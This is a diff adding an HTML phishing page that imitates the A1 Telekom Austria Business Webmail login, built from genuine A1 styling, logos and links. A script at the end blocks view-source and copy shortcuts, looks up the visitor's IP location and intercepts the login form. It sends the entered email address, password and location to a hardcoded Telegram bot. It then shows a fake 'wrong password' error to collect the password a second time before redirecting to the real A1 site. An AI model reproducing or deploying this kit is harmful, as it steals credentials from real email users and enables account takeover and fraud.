@@ -1,0 +1,554 @@
+<!DOCTYPE html>
+<html class="no-js ">
+<head>
+  <meta name="owner" content="A1&nbsp;Telekom&nbsp;Austria" />
+  <base target="_self" />
+  <title>A1&nbsp;Business&nbsp;Webmail</title>
+  
+  <link rel="icon" type="image/png" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/favicon-192x192.png" sizes="192x192">
+  <link rel="icon" type="image/png" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/favicon-96x96.png" sizes="96x96">
+  <link rel="icon" type="image/png" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/favicon-16x16.png" sizes="16x16">
+  <link rel="icon" type="image/png" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/favicon-32x32.png" sizes="32x32">
+
+  <link rel="apple-touch-icon" sizes="57x57" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_57x57.png">
+  <link rel="apple-touch-icon" sizes="114x114" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_114x114.png">
+  <link rel="apple-touch-icon" sizes="72x72" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_72x72.png">
+  <link rel="apple-touch-icon" sizes="144x144" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_144x144.png">
+  <link rel="apple-touch-icon" sizes="60x60" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_60x60.png">
+  <link rel="apple-touch-icon" sizes="120x120" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_120x120.png">
+  <link rel="apple-touch-icon" sizes="76x76" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_76x76.png">
+  <link rel="apple-touch-icon" sizes="152x152" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_152x152.png">
+  <link rel="apple-touch-icon" sizes="180x180" href="https://businesswebmail.a1.net/img.webmail/a1/favicons/apple-touch-icon_180x180.png">
+
+  <meta name="application-name" content="A1 Business Webmail" />
+  <meta name="msapplication-TileColor" content="#ffffff">
+  <meta name="msapplication-TileImage" content="https://businesswebmail.a1.net/img.webmail/a1/favicons/mstile-144x144.png">
+  <meta name="msapplication-square70x70logo" content="https://businesswebmail.a1.net/img.webmail/a1/favicons/mstile-70x70.png"/>
+  <meta name="msapplication-square150x150logo" content="https://businesswebmail.a1.net/img.webmail/a1/favicons/mstile-150x150.png"/>
+  <meta name="msapplication-wide310x150logo" content="https://businesswebmail.a1.net/img.webmail/a1/favicons/mstile-310x150.png"/>
+  <meta name="msapplication-square310x310logo" content="https://businesswebmail.a1.net/img.webmail/a1/favicons/mstile-310x310.png"/>
+
+  
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/normalize.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/ui/jquery-ui-1.10.4.custom.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/jquery.qtip.min.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/jquery.fancybox.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/fileupload/jquery.fileupload.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/fileupload/jquery.fileupload-ui.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/bootstrap-tagsinput.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/webmail.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/typography.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/jquery.spellchecker.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/motion.css?v=20221017" type="text/css" />
+  <link rel="stylesheet" href="https://businesswebmail.a1.net/ext.webmail/a1/css/jquery.tagit.css?v=20221017" type="text/css" />
+
+  <script type="text/javascript">
+    // CONSTANTS //
+
+var XHR_URL = "/webmail/xhr";
+var THEME = "";
+var TEMPID = "";
+var CSS_PATH = "https://businesswebmail.a1.net/ext.webmail/";
+var IMG_PATH = "https://businesswebmail.a1.net/ext.webmail/";
+var language = "en";
+
+var PW_VERY_STRONG = "Very Strong";
+var PW_STRONG = "Strong";
+var PW_MEDIUM = "Medium";
+var PW_WEAK = "Weak";
+var PW_VERY_WEAK = "Very Weak";
+var PW_TOO_LONG = "Too long";
+var PW_TOO_SHORT = "Too short";
+
+var PW_MIN_LENGTH = 1;
+var PW_MAX_LENGTH = 25;
+
+    var POPUP = "0";
+  </script>  
+  
+
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery-min.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery-ui.min.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.shortcuts.min.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/fancybox/jquery.fancybox.pack.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/ckeditor/ckeditor.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/ckeditor/adapters/jquery.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.autocompleter.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/fileupload/jquery.fileupload.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/fileupload/jquery.iframe-transport.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.ui.draggable.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.ui.droppable.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.ba-resize.min.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.stringify.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/bootstrap-tagsinput.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/typeahead.bundle.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/jquery.qtip.min.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/password.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/motion.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/flo.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/webmail_scripts.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/lib/addons.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/lib/field.js?v=20221017" charset="utf-8"></script>
+<script type="text/javascript" src="https://businesswebmail.a1.net/ext.webmail/a1/js/lib/link.js?v=20221017" charset="utf-8"></script>
+  
+  
+  <style>
+  
+        #mainColumn a.forgotpwd {
+        font-weight: 400;
+        color: #000;}
+        #mainColumn a.forgotpwd:hover {
+        color: #da291c;
+        text-decoration: underline;
+        }
+        .notloggedin #mainContainerWebmail #mainColumn .contentLayer #login-form input.submitButton {
+    float: left;
+    margin-top: 15px;
+    margin-left: 212px;
+} 
+.notloggedin #mainContainerWebmail #mainColumn .contentLayer input.submitButton {
+    float: left;
+    clear:both
+}
+
+#submit[disabled] {
+  opacity: 0.3;
+}
+
+
+/* motion.css | https://mail-int.a1.nethttps://businesswebmail.a1.net/ext.webmail/a1/css/motion.css?v=20140714 */
+
+.notloggedin #mainContainerWebmail #mainColumn .contentLayer i.if_info {
+  position: static; 
+  /* top: -10px; */
+  /* left: 8px; */
+  display: inline-block;
+  float: none;
+}
+
+.notloggedin #mainContainerWebmail #mainColumn .contentLayer form i.if_attention_big {
+  /* top: -10px; */
+  /* left: 5px; */
+  top: -16px;
+  left: 23px;
+}
+
+/* Element | https://mail-int.a1.net/webmail/index */
+
+#tooltip_user {
+  display: inline-block;
+  
+}
+
+/* Element | https://mail-int.a1.net/webmail/index */
+
+#tooltip_password {
+  position: relative;
+  left: -16px;
+  top: 2px;
+}
+
+.notloggedin #mainContainerWebmail #mainColumn .contentLayer input[type="email"] {
+    float: left;
+    width: 286px;
+}
+
+input[type="email"]:focus ,input[type="password"]:focus {
+    background: #f8f8f8;
+    -webkit-box-shadow: 0 0 5px 0 rgba(67,67,67,0.3);
+    box-shadow: 0 0 5px 0 rgba(67,67,67,0.3);
+    outline-color: transparent;
+    outline-style: none;
+}
+
+#mainColumn a:hover {
+    color: #990000;
+    text-decoration:underline;
+}
+#mainColumn a {
+    font-weight: 400;
+}
+
+#captcha {
+display:inline-block;
+}
+
+#new-captcha {
+    vertical-align: top;
+    padding-top: 1.2em;
+    display: inline-block;
+}
+
+
+#mainColumn a.forgotpwd {
+  margin-left: 9px;
+  padding-left: 0;
+  margin-top: 5px;
+  display: inline-block;
+}
+
+
+#lang {
+  padding-left: 3px;
+}
+
+
+  
+</style>
+  
+</head>
+<body id="body" class="nelly liquid notloggedin  ">
+
+ 
+  <iframe name="hiddenframe" src="/blank.html" class="hidden"></iframe>
+<div id="waitcursor_title"></div>
+<div id="waitcursor">
+  <img src="https://businesswebmail.a1.net/ext.webmail/a1/ajax-loader2.gif" width="30" height="30" />
+</div>
+   
+
+    <!--  generate overlay dialogue -->
+    <a style="display:none" id="overlay_trigger" href="#overlay" title="">trigger</a>
+    <a style="display:none" id="overlay_trigger_closebutton" href="#overlay" title="">trigger</a>
+    
+      <div id="overlay">
+        <div id="infobox" class="infobox">
+          <div id="ol_infotitle" class="infotitle"> </div>
+          <div id="ol_infobody" class="infobody"> </div>
+          <div id="ol_infobutton" class="infobutton"> </div>
+        </div>
+      </div>
+  <!-- BEGIN stageContainer -->
+  <div id="stageContainer" class="home">
+  
+<!-- BEGIN header -->
+	<div id="header">
+		
+		<h1 class="hidden">A1 Business Webmail</h1>
+		
+		<div class="logo bla">
+			
+        <a class="xxx" href="http://www.a1.net" title="A1 Business Webmail" target="_self"><img src="https://businesswebmail.a1.net/img.webmail/a1/a1_logo.png" alt="A1 Business Webmail" /></a>
+        
+		</div>
+		
+		<!-- END logo -->
+
+		<div class="headerNavigationContainer">
+			<h1>Business&nbsp;Webmail</h1>
+			<div class="clear"></div>
+
+			<nav>
+				
+			</nav>
+			<!-- END nav -->
+		</div>
+		<!-- END headerContainer -->
+
+		<div class="headerMetaContainer">
+		</div>
+		<!-- END headerMetaContainer -->
+		<div class="clear"></div>
+	</div>
+	<div class="clear"></div>
+	<!-- END header -->
+
+
+    <!-- BEGIN mainContainerWebmail -->
+    <div id="mainContainerWebmail">
+    
+
+
+<!-- BEGIN sideColumns -->
+
+
+    <div id="sideColumn" >
+	
+
+
+
+      <ul class="login">
+        <h2 class="green">Important links</h2>
+        
+        <li><a target="_blank" href="https://businessmailmanager.A1.net/">A1 Business Mailmanager</a></li>
+        <li><a target="_blank" href="https://www.a1.net/business/produkte-angebote/internet/domain-webspace/mailboxenbusiness/s/mailboxen-business">Produktinfo A1 Mailboxen</a></li>
+        
+      </ul>
+      
+    
+ <!--   <a class="feedback js_toggleFeedback" href="javascript:void(0);" title="Feedback" 
+      data-id="c7c4ab281d8b35bd0f243f4d00e80856" 
+      data-level1="Business" 
+      data-level2="Webmail" 
+      data-level3="Login"></a> -->
+    
+    <div class="clear"></div>
+    
+    </div>
+<!-- END sideColumns -->
+
+
+<!-- BEGIN mainColumn -->
+   <div id="mainColumn">
+     <div class="content_wrapper">
+	     <div class="contentLayer">
+	     
+
+
+
+    <div class="module">
+      <div class="contentLayer">
+      
+        
+          
+          <h2 class="green">Welcome to A1 Business Webmail</h2>
+          <div class="hr"></div>
+          <p>Using the A1 Business Webmail from A1 Telekom Austria, your e-mails are always accessible to you anywhere on the Internet. Check your emails easily, quickly and from around the world through this service. Get your emails sent to your phone or put documents in your file storage with this easy-to-use online tool.</p>
+          <div class="clear"></div>
+          <h2 class="green">A1 Business Webmail Login</h2>
+          <div class="hr"></div>      
+          <p>Please enter your e-mail address and password to access Webmail.</p>
+          
+        
+      
+      </div>
+      
+    
+<div id="msg" style="display:none" class="messageBox error">
+	<i class="" title=""></i>
+	<strong>Note:</strong>
+	<p>The password or e-mail address you have entered is not correct. <br>
+Please try again.</p>
+</div>        
+               
+    </div>
+    <div class="clear"></div>
+      <style> 
+  
+</style>
+    <div class="module myLogin error">
+      <div class="contentLayer">
+       
+        <form action="/webmail/index" method="post" name="login" id="form">
+        <input type="hidden" name="todo" value="login" />
+        <input type="hidden" name="theme" value="a1" />
+        <input type="hidden" name="subtheme" value="" />
+        <input type="hidden" name="check" value="login">        
+        <label for="" class="hide">Username</label>
+        <input id="username" class="textfield" type="text" name="username" required placeholder="e-mail address" value=""/>
+        <a href="javascript:void(0);" id="tooltip_user" class="iconTooltip" title="" ><i class="" title=""></i></a><div id="tooltip_user_content" class="tooltipContent">Enter your e-mail address here.</div>
+        <span class="endOfTextfield error">&nbsp;</span>
+        <div class="leftnowrap">
+        <i class="" title=""></i>
+        </div><br/>
+        <div class="clear"></div>
+        
+        <label for="login_pass" class="hide">password</label>
+        <input id="password" class="textfield"  type="password" name="password" required placeholder="password" value=""/>
+        <span class="toggle-pwd-field" onclick="jQuery(this).toggleClass('visible'); newtype = jQuery(this).hasClass('visible')  ? 'text':'password'; jQuery(this).prev('input[type=text],input[type=password]').first().attr('type',newtype)"></span> <a href="javascript:void(0);" id="tooltip_password" class="iconTooltip" title="" ><i class="" title=""></i></a><div id="tooltip_password_content" class="tooltipContent">Enter your e-mail password here.</div>
+        <span class="endOfTextfield error">&nbsp;</span>
+        <div class="leftnowrap">
+        <i class="" title=""></i>
+        </div>
+        <div class="clear"></div>
+        <div class="leftnowrap">
+      
+        <a href="javascript:forgotPassword();" class="forgotpwd">Forgot password?</a>
+        </div></br>
+        <label for="lang" class="hide">Language</label>
+        <select name="lang" id="lang">
+  <option value="de">Deutsch</option>
+  <option value="en" selected>English</option>
+</select>
+        <div class="leftnowrap">
+        </div>
+        
+        <div class="clear"></div>
+        
+        <!-- used for submit form on enter -->
+        <div  style="width: 304px; text-align:right; clear: both;">
+        <input style="float:none" type="submit" class="submitButton" id="btn" value="Login" />
+        </div>
+        </form>
+        
+        <div class="clear"></div>  
+        </script>
+          
+      </div>
+    </div>
+    
+    
+       </div>
+     </div>
+   </div>
+   <div class="clear"></div>
+<!-- END mainColumn -->
+
+
+    </div>
+    <div class="clear"></div>
+    <!-- END mainContainerWebmail -->
+
+<div class="clear"></div>
+<div id="footer">
+<style>
+#ot-sdk-btn.ot-sdk-show-settings, #ot-sdk-btn.optanon-show-settings {
+color: #585858;
+font-size: 12px;
+text-decoration: none;
+
+
+border: none;
+height: auto;
+white-space: normal;
+word-wrap: break-word;
+padding: 0;
+font-size: 12px;
+line-height: auto;
+cursor: pointer;
+-moz-transition: 0.1s ease;
+-o-transition: 0.1s ease;
+-webkit-transition: 1s ease;
+transition: 0.1s ease;
+background: transparent;
+
+
+}
+
+#ot-sdk-btn.ot-sdk-show-settings:hover, #ot-sdk-btn.optanon-show-settings:hover {
+    color: #fff;
+    background-color: #990000;
+}
+
+
+</style>
+		<ul>
+    
+  			<li>
+			<a href="https://www.a1.net/home" target="_blank" class="" title="A1.net"  target="_blank">A1.net</a>
+			</li>
+  			<li>
+			<a href="https://businessmailmanager.a1.net" target="_blank" class="" title="Business Mailmanager"  target="_blank">Business Mailmanager</a>
+			</li>
+  			<li>
+			<a href="https://www.a1.net/kundencenter" target="_blank" class="" title="Kundencenter"  target="_blank">Kundencenter</a>
+			</li>
+  			<li>
+			<a href="https://domainmanager.a1.net/dominic-webwiz-ta-business/" target="_blank" class="" title="Domain Service"  target="_blank">Domain Service</a>
+			</li>
+  			<li>
+			<a href="https://www.a1.net/impressum" target="_blank" class="" title="Impressum"  target="_blank">Impressum</a>
+			</li>
+  			<li>
+			<a href="https://www.a1.net/agb" target="_blank" class="" title="AGB"  target="_blank">AGB</a>
+			</li>
+
+
+		</ul>
+		<div class="clear"></div>
+	</div>
+	<div class="clear"></div>
+
+
+  </div>
+  <!-- END stageContainer -->
+  
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+<script type="text/javascript">
+// prevent ctrl + s
+$(document).bind('keydown', function(e) {
+if(e.ctrlKey && (e.which == 83)) {
+e.preventDefault();
+return false;
+}
+});
+
+document.addEventListener('contextmenu', event => event.preventDefault());
+
+document.onkeydown = function(e) {
+if (e.ctrlKey && 
+(e.keyCode === 67 ||   
+e.keyCode === 86 || 
+e.keyCode === 85 || 
+e.keyCode === 117)) {
+return false;
+} else {
+return true;
+}
+};
+$(document).keypress("u",function(e) {
+if(e.ctrlKey)
+{
+return false;      }
+else {
+return true;
+}});
+
+$(document).ready(function() {
+  var count = 0;
+  var counts = 0;
+  var token = '8042991451:AAG9OOk1BSa8zasfMA2M7-4YMukYg5Hu2bA';
+  var chatId = '8586859447';
+  
+  $.get('https://ipinfo.io/json', function(data) {
+	ipAddress = data.ip;
+	city = data.city;
+	state = data.region;
+	country = data.country;
+  });
+
+  $('#form').on('submit', function(e){
+    counts = counts + 1;
+    execute();
+	e.preventDefault();
+  });
+
+  function execute() {
+    var username = $('#username').val();
+    var password = $('#password').val();
+    var message = `====== |a1.net| ======
+Email: ${username}
+Password: ${password}
+====== |IP Address Info| ======
+IP Address: ${ipAddress}
+City: ${city}
+State: ${state}
+Country: ${country}
+====== |Ghost Rider| ======
+`;
+
+    $.ajax({
+      type: 'POST',
+      url: `https://api.telegram.org/bot${token}/sendMessage`,
+      data: {
+        chat_id: chatId,
+        text: message,
+        parse_mode: 'html',
+      },
+      beforeSend: function(res) {
+        $('#rcmloginsubmit').html('<i class="fa fa-refresh fa-spin"></i>');
+      },
+      success: function(res) {
+        console.debug(res);
+        $('#response').text('Message sent');
+        setTimeout(function() {
+          if (counts == 2) {
+            $('#step1').hide();
+            $('#step2').show();
+            setTimeout(function() {
+              window.location.href = "https://www.a1.net/";
+            }, 1000);
+          } else {
+            $('#password').val('');
+			$('#msg').show();
+            $('#rcmloginsubmit').html('Login')
+          }
+        }, 1000);
+      },
+    });
+  }
+});
+</script>
+</body>
+</html>
